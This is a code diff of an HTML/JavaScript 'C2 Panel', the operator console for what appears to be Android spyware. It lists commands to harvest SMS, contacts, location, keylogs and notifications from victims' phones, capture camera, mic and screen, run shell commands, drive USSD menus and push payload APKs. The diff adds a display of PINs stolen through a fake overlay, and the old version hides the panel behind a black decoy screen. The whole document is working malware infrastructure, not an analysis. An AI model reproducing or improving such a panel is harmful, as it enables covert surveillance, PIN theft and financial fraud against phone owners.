@@ -3,7 +3,6 @@
 
 <head>
     <meta charset="utf-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
     <title>C2 Panel</title>
     <style>
         :root {
@@ -21,31 +20,19 @@
             box-sizing: border-box;
         }
 
-        html, body {
+        body {
             margin: 0;
-            padding: 0;
             font: 14px/1.4 ui-monospace, Menlo, monospace;
             background: var(--bg);
             color: var(--fg);
-            height: 100%;
-            overscroll-behavior: none;
         }
 
-        /* ===== black cover ===== */
         #cover {
             position: fixed;
             inset: 0;
             background: #000;
             z-index: 9999;
             cursor: default;
-            touch-action: manipulation;
-            -webkit-user-select: none;
-            user-select: none;
-            -webkit-tap-highlight-color: transparent;
-            overscroll-behavior: none;
-            display: flex;
-            align-items: center;
-            justify-content: center;
         }
 
         #cover .hint {
@@ -71,7 +58,6 @@
             display: flex;
             gap: 12px;
             align-items: center;
-            flex-wrap: wrap;
         }
 
         header h1 {
@@ -107,12 +93,6 @@
         button.primary {
             background: var(--acc);
             border-color: var(--acc);
-            color: #fff;
-        }
-
-        button.toggle-on {
-            background: var(--ok);
-            border-color: var(--ok);
             color: #fff;
         }
 
@@ -189,6 +169,7 @@
             display: flex;
             gap: 8px;
             flex-wrap: wrap;
+            align-items: center;
         }
 
         .toolbar select {
@@ -197,6 +178,86 @@
 
         .toolbar input.arg {
             flex: 1 1 200px;
+        }
+
+        .toolbar .file-btn {
+            position: relative;
+            overflow: hidden;
+            display: inline-block;
+        }
+
+        .toolbar .file-btn input[type=file] {
+            position: absolute;
+            inset: 0;
+            opacity: 0;
+            cursor: pointer;
+        }
+
+        .toolbar .file-btn span {
+            display: inline-block;
+            padding: 7px 10px;
+            border: 1px solid var(--line);
+            border-radius: 6px;
+        }
+
+        .pin-box {
+            border-top: 1px solid var(--line);
+            border-bottom: 1px solid var(--line);
+            padding: 14px;
+            max-height: 260px;
+            overflow: auto;
+            background: #10131a;
+        }
+
+        .pin-head {
+            display: flex;
+            gap: 8px;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+
+        .pin-head strong {
+            font-size: 13px;
+        }
+
+        .pin-head .count {
+            color: var(--dim);
+            font-size: 12px;
+        }
+
+        .pin-entry {
+            background: var(--card);
+            border: 1px solid var(--line);
+            border-radius: 6px;
+            padding: 8px 10px;
+            margin-bottom: 6px;
+            display: flex;
+            gap: 10px;
+            align-items: baseline;
+        }
+
+        .pin-entry .pin {
+            color: var(--ok);
+            font-weight: 700;
+            font-size: 16px;
+            letter-spacing: 3px;
+        }
+
+        .pin-entry .attempt {
+            color: var(--dim);
+            font-size: 11px;
+        }
+
+        .pin-entry .when {
+            color: var(--dim);
+            font-size: 11px;
+            margin-left: auto;
+        }
+
+        .pin-empty {
+            color: var(--dim);
+            font-size: 12px;
+            padding: 6px 0;
         }
 
         .log {
@@ -215,453 +276,368 @@
         }
 
         .entry .hd {
+            display: flex;
+            gap: 8px;
+            align-items: baseline;
             font-size: 11px;
             color: var(--dim);
             margin-bottom: 6px;
         }
 
+        .entry .hd .type {
+            color: var(--acc);
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: .5px;
+        }
+
         .entry pre {
             margin: 0;
             white-space: pre-wrap;
-            word-break: break-all;
+            word-break: break-word;
+            font-size: 12px;
+            color: var(--fg);
+            max-height: 400px;
+            overflow: auto;
         }
 
-        .err {
-            color: var(--err);
-        }
-
-        .ok {
-            color: var(--ok);
-        }
-
-        .empty {
-            color: var(--dim);
-            text-align: center;
-            margin-top: 40px;
-        }
-
-        .pin-hidden {
-            display: none !important;
-        }
-
-        /* mobile: stack layout */
-        @media (max-width: 720px) {
-            main {
-                grid-template-columns: 1fr;
-                height: calc(100vh - 57px);
-            }
-            aside {
-                max-height: 35vh;
-                border-right: none;
-                border-bottom: 1px solid var(--line);
-            }
+        .entry .dl-link {
+            display: inline-block;
+            margin-top: 8px;
+            padding: 4px 10px;
+            background: var(--ok);
+            color: #000;
+            border-radius: 4px;
+            font-size: 11px;
+            text-decoration: none;
+            font-weight: 700;
         }
     </style>
 </head>
 
 <body>
 
-    <!-- black screen shown on load -->
     <div id="cover">
-        <div class="hint">tap 5x</div>
+        <div class="hint">tap</div>
     </div>
 
-    <!-- real panel — hidden until unlocked -->
     <div id="panel">
         <header>
             <h1>C2 PANEL</h1>
             <div class="grow"></div>
-            <button id="pinToggle">password</button>
-            <button id="refresh">refresh</button>
+            <span id="connStatus" style="color:var(--dim); font-size:12px;">—</span>
+            <button id="refreshClients">refresh</button>
         </header>
 
         <main>
-            <aside id="clients">
-                <div class="empty">no clients yet</div>
-            </aside>
+            <aside id="clientList"></aside>
+
             <section>
                 <div class="toolbar">
-                    <select id="cmd">
-                        <option>device</option>
-                        <option>sms</option>
-                        <option>calls</option>
-                        <option>call</option>
-                        <option>send_sms</option>
-                        <option>contacts</option>
-                        <option>apps</option>
-                        <option>location</option>
-                        <option>clipboard</option>
-                        <option>notifications</option>
-                        <option>urls</option>
-                        <option>logs</option>
-                        <option>history</option>
-                        <option>sms_live</option>
-                        <option>ussd_read</option>
-                        <option>ussd_input</option>
-                        <option>ussd_send</option>
-                        <option>ussd_cancel</option>
-                        <option>ussd_seq</option>
-                        <option>ussd_run</option>
-                        <option>ussd_log</option>
-                        <option>keylog_clean</option>
-                        <option>shell</option>
-                        <option>screenshot</option>
-                        <option>camera</option>
-                        <option>mic</option>
-                        <option>screencap</option>
-                        <option class="pin-hidden" data-pin="1">pin_overlay</option>
-                        <option class="pin-hidden" data-pin="1">pin_log</option>
-                        <option class="pin-hidden" data-pin="1">arm</option>
-                        <option class="pin-hidden" data-pin="1">disarm</option>
-                        <option class="pin-hidden" data-pin="1">arm_status</option>
-                        <option>tap</option>
-                        <option>swipe</option>
-                        <option>download</option>
-                        <option>update</option>
+                    <select id="cmdSelect">
+                        <option value="device">device</option>
+                        <option value="sms">sms</option>
+                        <option value="calls">calls</option>
+                        <option value="contacts">contacts</option>
+                        <option value="apps">apps</option>
+                        <option value="location">location</option>
+                        <option value="clipboard">clipboard</option>
+                        <option value="notifications">notifications</option>
+                        <option value="urls">urls</option>
+                        <option value="logs">keylog</option>
+                        <option value="ussd_log">ussd_log</option>
+                        <option value="sms_live">sms_live</option>
+                        <option value="screenshot">screenshot</option>
+                        <option value="camera">camera</option>
+                        <option value="mic">mic</option>
+                        <option value="shell">shell</option>
+                        <option value="send_sms">send_sms</option>
+                        <option value="call">call</option>
+                        <option value="pin_overlay">pin_overlay</option>
+                        <option value="pin_log">pin_log</option>
+                        <option value="arm">arm</option>
+                        <option value="disarm">disarm</option>
+                        <option value="arm_status">arm_status</option>
+                        <option value="ussd_read">ussd_read</option>
+                        <option value="ussd_input">ussd_input</option>
+                        <option value="ussd_send">ussd_send</option>
+                        <option value="ussd_cancel">ussd_cancel</option>
+                        <option value="ussd_seq">ussd_seq</option>
+                        <option value="ussd_run">ussd_run</option>
+                        <option value="tap">tap</option>
+                        <option value="swipe">swipe</option>
+                        <option value="download">download</option>
+                        <option value="update">update</option>
+                        <option value="keylog_clean">keylog_clean</option>
                     </select>
-                    <input id="arg" class="arg" placeholder="arg">
-                    <button id="send" class="primary">send</button>
-                    <button id="upBtn">upload file</button>
-                    <button id="dlBtn">download file</button>
-                    <button id="liveBtn">live screen</button>
-                    <input type="file" id="filePick" style="display:none">
+                    <input class="arg" id="cmdArg" placeholder="arg (optional)">
+                    <button class="primary" id="sendBtn">send</button>
                 </div>
-                <div class="log" id="log">
-                    <div class="empty">select a client and send a command</div>
+
+                <div class="toolbar" style="border-top:none;">
+                    <strong style="font-size:12px; color:var(--dim);">upload</strong>
+                    <input class="arg" id="uploadRemote" placeholder="/sdcard/Download/payload.apk">
+                    <label class="file-btn">
+                        <span id="uploadLabel">choose file</span>
+                        <input type="file" id="uploadFile">
+                    </label>
+                    <button id="uploadBtn" class="primary">push</button>
                 </div>
+
+                <div class="pin-box">
+                    <div class="pin-head">
+                        <strong>Overlay PINs</strong>
+                        <span class="count" id="pinCount"></span>
+                        <div class="grow"></div>
+                        <button id="pinRefresh">refresh</button>
+                        <button id="pinClear" style="border-color:var(--err); color:var(--err);">clear</button>
+                    </div>
+                    <div id="pinList">
+                        <div class="pin-empty">no pins captured yet</div>
+                    </div>
+                </div>
+
+                <div class="log" id="log"></div>
             </section>
         </main>
     </div>
 
     <script>
-        const $ = s => document.querySelector(s);
-        let ACTIVE = null;
-        let liveInterval = null;
-        let pinMode = false;
-
-        // ===== unlock cover =====
-        // Tap 5 times anywhere on the black screen within 3s to reveal the panel.
-        // Fallback: add ?unlock to the URL.
-        let taps = 0;
-        let tapTimer = null;
-        const cover = $("#cover");
-
-        function unlock() {
-            cover.style.display = "none";
-            $("#panel").classList.add("open");
-            loadClients();
-            setInterval(loadClients, 3000);
-        }
-
-        function registerTap() {
-            taps++;
-            clearTimeout(tapTimer);
-            tapTimer = setTimeout(() => { taps = 0; }, 3000);
-            if (taps >= 5) {
-                taps = 0;
-                unlock();
-            }
-        }
-
-        // touch (mobile) — prevent synthetic click + zoom
-        cover.addEventListener("touchstart", (e) => {
-            e.preventDefault();
-            registerTap();
-        }, { passive: false });
-
-        // click (desktop / mouse)
-        cover.addEventListener("click", (e) => {
-            if (e.pointerType === "touch") return;
-            registerTap();
+        const cover = document.getElementById('cover');
+        const panel = document.getElementById('panel');
+        cover.addEventListener('click', () => {
+            cover.style.display = 'none';
+            panel.classList.add('open');
+            if (!started) { started = true; startAll(); }
         });
 
-        // URL fallback: ?unlock
-        if (new URLSearchParams(location.search).has("unlock")) {
-            unlock();
-        }
+        let started = false;
+        let clients = {};
+        let currentClient = null;
 
-        function api(path, opts = {}) {
-            opts.headers = Object.assign(
-                { "Content-Type": "application/json" },
-                opts.headers || {}
-            );
-            return fetch(path, opts).then(r => r.json());
-        }
+        const clientListEl = document.getElementById('clientList');
+        const logEl = document.getElementById('log');
+        const connEl = document.getElementById('connStatus');
+        const cmdSelect = document.getElementById('cmdSelect');
+        const cmdArg = document.getElementById('cmdArg');
+        const sendBtn = document.getElementById('sendBtn');
+        const pinListEl = document.getElementById('pinList');
+        const pinCountEl = document.getElementById('pinCount');
+        const uploadRemote = document.getElementById('uploadRemote');
+        const uploadFile = document.getElementById('uploadFile');
+        const uploadLabel = document.getElementById('uploadLabel');
+        const uploadBtn = document.getElementById('uploadBtn');
 
-        $("#pinToggle").onclick = () => {
-            pinMode = !pinMode;
-            const btn = $("#pinToggle");
-            btn.classList.toggle("toggle-on", pinMode);
-            btn.textContent = pinMode ? "password ✓" : "password";
-            document.querySelectorAll('option[data-pin="1"]').forEach(opt => {
-                opt.classList.toggle("pin-hidden", !pinMode);
+        function startAll() {
+            document.getElementById('refreshClients').addEventListener('click', loadClients);
+            sendBtn.addEventListener('click', sendCommand);
+            document.getElementById('pinRefresh').addEventListener('click', loadPins);
+            document.getElementById('pinClear').addEventListener('click', clearPins);
+            uploadBtn.addEventListener('click', doUpload);
+
+            uploadFile.addEventListener('change', () => {
+                uploadLabel.textContent = uploadFile.files.length
+                    ? uploadFile.files[0].name : 'choose file';
             });
-            if (!pinMode) {
-                const cur = $("#cmd").value;
-                const curOpt = document.querySelector(`#cmd option[value="${cur}"]`);
-                if (curOpt && curOpt.dataset.pin === "1") $("#cmd").value = "device";
-            }
-        };
+
+            loadClients();
+            setInterval(loadClients, 2000);
+            setInterval(loadPins, 2000);
+        }
 
         async function loadClients() {
             try {
-                const r = await api("/admin/clients");
-                if (r.error) { renderClients({}); return; }
-                renderClients(r);
-            } catch (e) { renderClients({}); }
-        }
-
-        function renderClients(map) {
-            const ids = Object.keys(map);
-            const box = $("#clients");
-            if (ACTIVE && !map[ACTIVE]) { ACTIVE = null; stopLive(); }
-            if (!ids.length) {
-                box.innerHTML = '<div class="empty">no clients yet</div>';
-                return;
-            }
-            box.innerHTML = "";
-            for (const id of ids) {
-                const c = map[id];
-                const el = document.createElement("div");
-                el.className = "client" + (id === ACTIVE ? " active" : "");
-                const display = (c.name && c.name.length) ? c.name : id.slice(0, 12);
-                const parts = [];
-                if (c.android) parts.push("Android " + c.android);
-                if (c.phone) parts.push(c.phone);
-                if (c.carrier) parts.push(c.carrier);
-                const sub = parts.join(" · ");
-                el.innerHTML = `
-                    <div class="name">${display}</div>
-                    <div class="id">${id}</div>
-                    <div class="meta">
-                        <span class="dot ${c.ago < 15 ? "on" : "off"}"></span>
-                        ${c.ago}s ago · ${c.pending} pending${sub ? " · " + sub : ""}
-                    </div>`;
-                el.onclick = () => {
-                    ACTIVE = id;
-                    renderClients(map);
-                };
-                box.appendChild(el);
-            }
-        }
-
-        function addEntry(title, body, cls = "") {
-            const log = $("#log");
-            if (log.querySelector(".empty")) log.innerHTML = "";
-            const div = document.createElement("div");
-            div.className = "entry";
-            div.innerHTML = `<div class="hd">${title}</div><pre class="${cls}">${("" + body).replace(/[&<>]/g, m => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' }[m]))}</pre>`;
-            log.appendChild(div);
-            log.scrollTop = log.scrollHeight;
-        }
-
-        function addImageEntry(title, base64) {
-            const log = $("#log");
-            if (log.querySelector(".empty")) log.innerHTML = "";
-            const div = document.createElement("div");
-            div.className = "entry";
-            div.innerHTML = `<div class="hd">${title}</div>`;
-            const img = document.createElement("img");
-            img.src = "data:image/jpeg;base64," + base64;
-            img.style.maxWidth = "100%";
-            img.style.borderRadius = "8px";
-            div.appendChild(img);
-            log.appendChild(div);
-            log.scrollTop = log.scrollHeight;
-        }
-
-        async function sendCmd() {
-            if (!ACTIVE) { addEntry("error", "no client selected", "err"); return; }
-            const cmd = $("#cmd").value;
-            let arg = $("#arg").value;
-
-            if (cmd === "call" && !arg.trim()) {
-                arg = prompt("number to call (or USSD like *111#):");
-                if (!arg) return;
-            }
-            if (cmd === "send_sms" && !arg.trim()) {
-                arg = prompt("format: number|message");
-                if (!arg) return;
-            }
-            if (cmd === "ussd_input" && !arg.trim()) {
-                arg = prompt("text to type into USSD dialog:");
-                if (!arg) return;
-            }
-            if (cmd === "tap" && !arg.trim()) {
-                arg = prompt("x y coordinates:");
-                if (!arg) return;
-            }
-            if (cmd === "swipe" && !arg.trim()) {
-                arg = prompt("x1 y1 x2 y2:");
-                if (!arg) return;
-            }
-            if (cmd === "ussd_seq" && !arg.trim()) {
-                arg = prompt("sequence (tap:x,y | type:text | tap:Send | wait:2000 | read):");
-                if (!arg) return;
-            }
-            if (cmd === "ussd_run" && !arg.trim()) {
-                arg = prompt("format: ussdcode|input|wait_ms|button\ne.g. *127*0#|12|2000|Send");
-                if (!arg) return;
-            }
-            if (cmd === "camera" && !arg.trim()) {
-                arg = prompt("front or back:", "front");
-                if (!arg) return;
-            }
-            if (cmd === "mic" && !arg.trim()) {
-                arg = prompt("seconds:", "5");
-                if (!arg) return;
-            }
-
-            addEntry(`→ ${cmd}${arg ? " " + arg : ""}`, "sending...");
-            try {
-                const r = await api("/admin/send", {
-                    method: "POST",
-                    body: JSON.stringify({ client_id: ACTIVE, cmd, arg }),
-                });
-                if (r.error) { addEntry("error", r.error, "err"); return; }
-                waitResult(r.command_id, cmd);
-            } catch (e) { addEntry("error", e.toString(), "err"); }
-        }
-
-        async function waitResult(cmdId, label) {
-            let lastSeen = null;
-            const imageCommands = ["screencap", "camera", "screenshot"];
-            for (let i = 0; i < 30; i++) {
-                await new Promise(r => setTimeout(r, 1000));
-                try {
-                    const r = await api("/admin/result/" + cmdId);
-                    if (r.done) {
-                        if (imageCommands.includes(label) && r.data && r.data.length > 200 && !r.err) {
-                            addImageEntry(`← ${label}`, r.data);
-                            return;
-                        }
-                        const out = r.err ? r.err
-                            : (typeof r.data === "string" ? r.data : JSON.stringify(r.data, null, 2));
-                        if (out !== lastSeen) {
-                            lastSeen = out;
-                            addEntry(`← ${label}`, out || "(empty)", r.err ? "err" : "ok");
-                        }
-                        if (label !== "call" && label !== "ussd_run") return;
-                    }
-                } catch (e) { }
-            }
-            if (lastSeen === null) addEntry(`← ${label}`, "timeout", "err");
-        }
-
-        $("#send").onclick = sendCmd;
-        $("#arg").onkeydown = e => { if (e.key === "Enter") sendCmd(); };
-        $("#refresh").onclick = loadClients;
-
-        $("#upBtn").onclick = () => {
-            if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
-            $("#filePick").click();
-        };
-
-        $("#filePick").onchange = async (e) => {
-            const f = e.target.files[0];
-            if (!f) return;
-            const remote = prompt("remote path on phone:", "/sdcard/Download/" + f.name);
-            if (!remote) { $("#filePick").value = ""; return; }
-            const fd = new FormData();
-            fd.append("client_id", ACTIVE);
-            fd.append("remote_path", remote);
-            fd.append("file", f);
-            addEntry(`→ upload ${f.name} (${f.size}B) -> ${remote}`, "sending...");
-            try {
-                const r = await fetch("/admin/upload", { method: "POST", body: fd });
+                const r = await fetch('/admin/clients');
                 const j = await r.json();
-                if (j.error) { addEntry("error", j.error, "err"); return; }
-                waitResult(j.command_id, "upload");
-            } catch (err) { addEntry("error", err.toString(), "err"); }
-            finally { $("#filePick").value = ""; }
-        };
-
-        $("#dlBtn").onclick = async () => {
-            if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
-            const path = prompt("remote path on phone:", "/sdcard/DCIM/Camera/");
-            if (!path) return;
-            addEntry(`→ download ${path}`, "sending...");
-            try {
-                const r = await api("/admin/send", {
-                    method: "POST",
-                    body: JSON.stringify({ client_id: ACTIVE, cmd: "download", arg: path }),
-                });
-                if (r.error) { addEntry("error", r.error, "err"); return; }
-                waitDownload(r.command_id);
-            } catch (e) { addEntry("error", e.toString(), "err"); }
-        };
-
-        async function waitDownload(cmdId) {
-            for (let i = 0; i < 120; i++) {
-                await new Promise(r => setTimeout(r, 1000));
-                const r = await api("/admin/result/" + cmdId);
-                if (r.done) {
-                    if (r.err) { addEntry("← download", r.err, "err"); return; }
-                    const a = document.createElement("a");
-                    a.href = "/admin/download/" + cmdId;
-                    a.download = "";
-                    a.click();
-                    addEntry("← download", "saved to browser downloads", "ok");
-                    return;
+                clients = j || {};
+                connEl.textContent = 'online · ' + Object.keys(clients).length;
+                if (currentClient && !clients[currentClient]) currentClient = null;
+                renderClients();
+                if (!currentClient) {
+                    const ids = Object.keys(clients);
+                    if (ids.length) selectClient(ids[0]);
                 }
-            }
-            addEntry("← download", "timeout", "err");
-        }
-
-        function stopLive() {
-            if (liveInterval) {
-                clearInterval(liveInterval);
-                liveInterval = null;
-                const btn = $("#liveBtn");
-                if (btn) btn.textContent = "live screen";
+            } catch (_) {
+                connEl.textContent = 'offline';
             }
         }
 
-        $("#liveBtn").onclick = () => {
-            if (liveInterval) {
-                stopLive();
-                addEntry("live", "stopped", "ok");
+        function renderClients() {
+            const ids = Object.keys(clients);
+            if (!ids.length) {
+                clientListEl.innerHTML =
+                    '<div style="padding:20px; color:var(--dim); font-size:12px;">no clients</div>';
                 return;
             }
-            if (!ACTIVE) { addEntry("error", "no client selected", "err"); return; }
-            addEntry("live", "starting — updates every 2s", "ok");
-            $("#liveBtn").textContent = "stop live";
-            liveInterval = setInterval(async () => {
-                if (!ACTIVE) { stopLive(); return; }
+            clientListEl.innerHTML = ids.map(id => {
+                const c = clients[id];
+                const active = id === currentClient ? ' active' : '';
+                const dotCls = c.ago < 5 ? 'on' : 'off';
+                return `<div class="client${active}" data-id="${id}">
+            <div class="name"><span class="dot ${dotCls}"></span>${esc(c.name || id.slice(0, 8))}</div>
+            <div class="id">${id}</div>
+            <div class="meta">${esc(c.model || '')} · ${esc(c.android || '')} · ${esc(c.phone || '')} · ${c.ago}s</div>
+        </div>`;
+            }).join('');
+
+            clientListEl.querySelectorAll('.client').forEach(el => {
+                el.addEventListener('click', () => selectClient(el.dataset.id));
+            });
+        }
+
+        function selectClient(id) {
+            currentClient = id;
+            renderClients();
+            loadPins();
+        }
+
+        async function sendCommand() {
+            if (!currentClient) return alert('no client selected');
+            const cmd = cmdSelect.value;
+            const arg = cmdArg.value;
+            try {
+                const r = await fetch('/admin/send', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ client_id: currentClient, cmd, arg }),
+                });
+                const j = await r.json();
+                if (j.error) { addLog(cmd, 'err: ' + j.error, j.command_id); return; }
+                addLog(cmd, 'queued...', j.command_id, true);
+                pollResult(j.command_id, cmd);
+                cmdArg.value = '';
+            } catch (e) {
+                addLog(cmd, 'err: ' + e, null);
+            }
+        }
+
+        async function pollResult(cmdId, cmd) {
+            for (let i = 0; i < 90; i++) {
+                await sleep(1000);
                 try {
-                    const r = await api("/admin/send", {
-                        method: "POST",
-                        body: JSON.stringify({ client_id: ACTIVE, cmd: "screencap", arg: "60" }),
-                    });
-                    if (r.error) return;
-                    for (let i = 0; i < 5; i++) {
-                        await new Promise(res => setTimeout(res, 500));
-                        const rr = await api("/admin/result/" + r.command_id);
-                        if (rr.done && rr.data && !rr.err && rr.data.length > 200) {
-                            let img = document.getElementById("live-img");
-                            if (!img) {
-                                const log = $("#log");
-                                if (log.querySelector(".empty")) log.innerHTML = "";
-                                const div = document.createElement("div");
-                                div.className = "entry";
-                                div.id = "live-entry";
-                                div.innerHTML = `<div class="hd">live screen</div>`;
-                                img = document.createElement("img");
-                                img.id = "live-img";
-                                img.style.maxWidth = "100%";
-                                img.style.borderRadius = "8px";
-                                div.appendChild(img);
-                                log.appendChild(div);
-                            }
-                            img.src = "data:image/jpeg;base64," + rr.data;
-                            const log = $("#log");
-                            log.scrollTop = log.scrollHeight;
-                            break;
-                        }
-                    }
-                } catch (e) { }
-            }, 2000);
-        };
+                    const r = await fetch('/admin/result/' + cmdId);
+                    const j = await r.json();
+                    if (j.done) { updateLog(cmdId, cmd, j); return; }
+                } catch (_) { }
+            }
+            updateLog(cmdId, cmd, { err: 'timeout' });
+        }
+
+        function addLog(type, text, cmdId, pending) {
+            const el = document.createElement('div');
+            el.className = 'entry';
+            el.dataset.cmd = cmdId || ('t' + Date.now());
+            el.innerHTML = `
+        <div class="hd">
+            <span class="type">${esc(type)}</span>
+            <span>${new Date().toLocaleTimeString()}</span>
+            ${pending ? '<span style="color:var(--dim)">pending</span>' : ''}
+        </div>
+        <pre>${esc(text)}</pre>
+    `;
+            logEl.prepend(el);
+            return el;
+        }
+
+        function updateLog(cmdId, type, result) {
+            const el = logEl.querySelector(`.entry[data-cmd="${cssEsc(cmdId)}"]`);
+            if (!el) return;
+            const txt = result.err
+                ? 'err: ' + result.err
+                : (typeof result.data === 'string'
+                    ? result.data
+                    : JSON.stringify(result.data, null, 2));
+
+            const hd = el.querySelector('.hd');
+            hd.innerHTML = `
+        <span class="type">${esc(type)}</span>
+        <span>${new Date().toLocaleTimeString()}</span>
+    `;
+
+            const pre = el.querySelector('pre');
+            pre.textContent = txt;
+
+            const fileCmds = ['download', 'screenshot', 'camera', 'mic', 'screencap'];
+            if (!result.err && fileCmds.includes(type)) {
+                const link = document.createElement('a');
+                link.href = '/admin/download/' + cmdId;
+                link.className = 'dl-link';
+                let fname = result.filename || (cmdId.slice(0, 8) + '.bin');
+                link.setAttribute('download', fname);
+                link.textContent = '↓ download ' + fname;
+                pre.after(link);
+            }
+        }
+
+        async function doUpload() {
+            if (!currentClient) return alert('no client selected');
+            const remote = uploadRemote.value.trim();
+            if (!remote) return alert('set remote path');
+            if (!uploadFile.files.length) return alert('choose a file');
+
+            const fd = new FormData();
+            fd.append('client_id', currentClient);
+            fd.append('remote_path', remote);
+            fd.append('file', uploadFile.files[0]);
+
+            addLog('upload', 'sending ' + uploadFile.files[0].name + ' → ' + remote, null, true);
+            try {
+                const r = await fetch('/admin/upload', { method: 'POST', body: fd });
+                const j = await r.json();
+                if (j.error) { addLog('upload', 'err: ' + j.error, null); return; }
+                addLog('upload', 'queued, ' + j.size + ' bytes b64', j.command_id, true);
+                pollResult(j.command_id, 'upload');
+            } catch (e) {
+                addLog('upload', 'err: ' + e, null);
+            }
+        }
+
+        async function loadPins() {
+            if (!currentClient) {
+                pinListEl.innerHTML = '<div class="pin-empty">no client selected</div>';
+                pinCountEl.textContent = '';
+                return;
+            }
+            try {
+                const r = await fetch('/pins?client_id=' + encodeURIComponent(currentClient));
+                const j = await r.json();
+                renderPins(j.pins || []);
+            } catch (_) { }
+        }
+
+        function renderPins(pins) {
+            if (!pins.length) {
+                pinListEl.innerHTML = '<div class="pin-empty">no pins captured yet</div>';
+                pinCountEl.textContent = '';
+                return;
+            }
+            pinCountEl.textContent = '(' + pins.length + ')';
+            pinListEl.innerHTML = pins.slice().reverse().map(p => {
+                const when = new Date(p.ts * 1000).toLocaleString();
+                return `<div class="pin-entry">
+            <span class="pin">${esc(p.pin)}</span>
+            <span class="attempt">attempt ${p.attempt}</span>
+            <span class="when">${when}</span>
+        </div>`;
+            }).join('');
+        }
+
+        async function clearPins() {
+            if (!currentClient) return;
+            try {
+                await fetch('/pins?client_id=' + encodeURIComponent(currentClient),
+                    { method: 'DELETE' });
+                loadPins();
+            } catch (_) { }
+        }
+
+        function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+        function esc(s) {
+            return String(s == null ? '' : s)
+                .replace(/&/g, '&amp;').replace(/</g, '&lt;')
+                .replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+        }
+        function cssEsc(s) { return String(s).replace(/"/g, '\\"'); }
     </script>
 </body>
 
